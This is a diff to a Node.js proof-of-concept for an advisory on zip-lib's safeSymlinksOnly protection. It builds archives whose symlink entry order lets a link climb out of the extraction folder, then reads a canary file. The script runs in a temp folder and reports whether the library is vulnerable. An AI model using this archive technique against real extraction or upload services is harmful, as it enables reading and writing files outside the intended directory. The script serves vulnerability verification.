@@ -1,18 +1,45 @@
-const fs = require('fs'), path = require('path'), zl = require('zip-lib'), yazl = require('yazl');
-function mk(entries, out) { return new Promise(res => { const z = new yazl.ZipFile();
-  for (const [n, data, mode] of entries) z.addBuffer(Buffer.from(data), n, { mode });
-  z.outputStream.pipe(fs.createWriteStream(out)).on('close', res); z.end(); }); }
+// GHSA-j64q-vqjm-vm28: zip-lib safeSymlinksOnly bypass by entry order.
+// Everything happens in a temporary folder. The "secret" is a canary created here.
+const fs = require("fs"), os = require("os"), path = require("path");
+const zl = require("zip-lib"), yazl = require("yazl");
+const LINK = 0o120777;
+
+function makeZip(entries, out) {
+  return new Promise((done) => {
+    const zip = new yazl.ZipFile();
+    for (const [name, target] of entries) zip.addBuffer(Buffer.from(target), name, { mode: LINK });
+    zip.outputStream.pipe(fs.createWriteStream(out)).on("close", done);
+    zip.end();
+  });
+}
+
+// climb(3) = "a/a/a/../../.." : stays in place as text, climbs 3 levels once a -> .
+const climb = (n) => [...Array(n).fill("a"), ...Array(n).fill("..")].join("/");
+
 (async () => {
-  console.log('zip-lib', require('zip-lib/package.json').version, process.version);
-  fs.mkdirSync('/tmp/w'); fs.writeFileSync('/tmp/w/secret.txt', 'canary-4821\n');
-  for (const [nome, ordem] of [['control a->. then b->a/..', [['a', '.'], ['b', 'a/..']]], ['reversed b->a/.. then a->.', [['b', 'a/..'], ['a', '.']]]]) {
-    const dir = `/tmp/w/out-${ordem[0][0]}`;
-    await mk(ordem.map(([n, t]) => [n, t, 0o120777]), '/tmp/w/e.zip');
-    try { await zl.extract('/tmp/w/e.zip', dir, { safeSymlinksOnly: true });
-      console.log(nome, '-> ACCEPTED; b resolves to', fs.realpathSync(`${dir}/b`), '| read:', fs.readFileSync(`${dir}/b/secret.txt`, 'utf8').trim());
-    } catch (e) { console.log(nome, '-> refused:', e.name); }
+  const pkg = path.join(path.dirname(require.resolve("zip-lib")), "..", "package.json");
+  console.log("zip-lib", JSON.parse(fs.readFileSync(pkg)).version, "node", process.version);
+  const base = fs.realpathSync.native(fs.mkdtempSync(path.join(os.tmpdir(), "zl-")));
+  const work = path.join(base, "srv", "uploads");
+  fs.mkdirSync(work, { recursive: true });
+  fs.writeFileSync(path.join(base, "secret.txt"), "canary-4821");
+
+  const cases = [
+    ["plain ../", [["b", "../../../secret.txt"]]],
+    ["a first, then b", [["a", "."], ["b", climb(3) + "/secret.txt"]]],
+    ["b first, then a", [["b", climb(3) + "/secret.txt"], ["a", "."]]],
+  ];
+  let leaked = false;
+  for (const [i, [label, entries]] of cases.entries()) {
+    const zip = path.join(base, i + ".zip"), out = path.join(work, "job" + i);
+    await makeZip(entries, zip);
+    try {
+      await zl.extract(zip, out, { safeSymlinksOnly: true });
+      const data = fs.readFileSync(path.join(out, "b"), "utf8");
+      leaked = true;
+      console.log(label.padEnd(16), "ACCEPTED, read outside the folder:", data);
+    } catch (e) { console.log(label.padEnd(16), "refused:", e.name); }
   }
-  await mk([['b/write.txt', 'x', 0o100644]], '/tmp/w/f.zip');
-  try { await zl.extract('/tmp/w/f.zip', '/tmp/w/out-b'); console.log('write through b: went through', fs.existsSync('/tmp/w/write.txt')); }
-  catch (e) { console.log('write through b: refused', e.name); }
+  fs.rmSync(base, { recursive: true, force: true });
+  console.log(leaked ? "VULNERABLE" : "not vulnerable");
 })();
